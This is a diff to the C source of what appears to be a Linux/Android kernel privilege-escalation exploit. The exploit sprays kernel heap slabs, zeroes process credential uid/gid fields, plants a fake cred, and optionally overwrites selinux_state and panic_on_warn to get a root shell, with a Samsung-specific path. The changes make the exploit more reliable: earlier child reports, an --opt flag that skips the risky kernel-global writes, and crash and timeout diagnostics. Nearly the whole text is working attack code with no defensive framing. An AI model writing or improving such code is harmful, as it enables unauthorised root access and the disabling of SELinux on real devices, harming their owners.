@@ -2786,6 +2786,7 @@ static int stage_write(unsigned long long target, int mode,
 #define SPRAY_POST 20000
 /* How long phase 2 waits for the parent's page_free before giving up. */
 #define SPRAY_WINDOW_MS 14000
+static int g_opt_writes;
 static _Atomic int g_burst, g_burst2, g_stop_spray;
 /* Set by the parent the moment page_free for the victim slab appears in the
  * trace.  The spray holds its queue capacity until this is set and only then
@@ -3912,6 +3913,14 @@ static int wait_child_main(const char *mode, int samsung)
     rep.euid = (int)syscall(SYS_geteuid);
     logf("[child] A woke uid=%d euid=%d mode=%s sb=0x%x\n", rep.uid, rep.euid,
          mode, (unsigned)syscall(SYS_prctl, 28, 0, 0, 0, 0));
+    /*
+     * Send the report the moment the child is alive.  The parent must
+     * learn that the child survived the wake even if a later step
+     * (setresgid/setuid/exec) never returns.
+     */
+    (void)write(4, &rep, sizeof(rep));
+    close(4);
+    logf("[child] A2 report sent uid=%d euid=%d\n", rep.uid, rep.euid);
 
     if (!strcmp(mode, "fake"))
     {
@@ -4022,12 +4031,8 @@ static int wait_child_main(const char *mode, int samsung)
         rep.reuid = (int)eu;
         rep.rsuid = (int)su;
     }
-    (void)write(4, &rep, sizeof(rep));
-    close(4);
-    logf("[child] D report written uid=%d euid=%d setuid=%d errno=%d "
-         "resuid=%d/%d/%d\n",
-         rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno, rep.ruid,
-         rep.reuid, rep.rsuid);
+    logf("[child] D setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+         rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid);
     log_proc_ids(getpid());
     logf("[child] E exec sh\n");
     if (rep.setuid_ret != 0 || rep.reuid != 0)
@@ -4176,6 +4181,11 @@ int main(int argc, char **argv)
             }
             app_protocol = atoi(argv[argi + 1]);
             argi += 2;
+        }
+        else if (!strcmp(argv[argi], "--opt"))
+        {
+            g_opt_writes = 1;
+            argi++;
         }
         else if (!strcmp(argv[argi], "--samsung"))
         {
@@ -4445,6 +4455,17 @@ int main(int argc, char **argv)
             if (!landed)
                 park_forever("uid block zeroing failed");
             logf("[+] plant %d/%d landed (uid[%d])\n", i + 1, nz, zidx[i]);
+            {
+                int cst = 0;
+                pid_t cw = waitpid(C, &cst, WNOHANG);
+
+                if (cw == C)
+                {
+                    logf("[!] child died during plant %d/%d status=%#x\n",
+                         i + 1, nz, cst);
+                    park_forever("child died before the wake");
+                }
+            }
         }
         logf("[+] uid/gid block zeroed\n");
     }
@@ -4486,13 +4507,29 @@ int main(int argc, char **argv)
             park_forever("fake cred write failed");
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
-        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                        "selinux", raw, NULL))
-            park_forever("selinux write failed");
-        if (read_panic_on_warn() != 0 &&
-            stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                        "panic_on_warn", raw, NULL))
-            park_forever("panic_on_warn write failed");
+        /*
+         * The two optional kernel-global writes are mode-0 writes, and a
+         * mode-0 write needs parent == 0, which makes rb_erase publish the
+         * target as the victim's timer-tree root.  The exit path then
+         * walks that fake node, so the 24 bytes around the target must be
+         * zero -- they are not under our control for a kernel global.
+         * Skip both by default; the fake cred already carries the kernel
+         * SELinux sid, so a root shell does not need them.
+         */
+        if (g_opt_writes)
+        {
+            if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
+                            "selinux", raw, NULL))
+                park_forever("selinux write failed");
+            if (read_panic_on_warn() != 0 &&
+                stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
+                            "panic_on_warn", raw, NULL))
+                park_forever("panic_on_warn write failed");
+        }
+        else
+        {
+            logf("[+] skipping the optional selinux/panic_on_warn writes\n");
+        }
         if (g_samsung_stage)
         {
             /*
@@ -4543,9 +4580,40 @@ int main(int argc, char **argv)
 
     {
         int st = 0;
+        int got = 0;
+        long t0 = now_ms();
 
-        if (waitpid(C, &st, 0) == C)
-            logf("[+] child exit status=%#x\n", st);
+        while (now_ms() - t0 < 15000)
+        {
+            pid_t w = waitpid(C, &st, WNOHANG);
+
+            if (w == C)
+            {
+                got = 1;
+                break;
+            }
+            if (w < 0)
+                break;
+            usleep(200000);
+        }
+        if (got)
+        {
+            if (WIFEXITED(st))
+                logf("[+] child exited code=%d status=%#x\n", WEXITSTATUS(st), st);
+            else if (WIFSIGNALED(st))
+                logf("[+] child killed by signal=%d status=%#x\n",
+                     WTERMSIG(st), st);
+            else
+                logf("[+] child status=%#x\n", st);
+        }
+        else
+        {
+            logf("[!] child still alive after 15s; dumping state\n");
+            log_proc_ids(C);
+            log_proc_read(C, "wchan");
+            log_proc_read(C, "syscall");
+            log_proc_read(C, "stack");
+        }
     }
     if (g_fake_stage)
         park_forever("fake cred page held; reboot to clean");
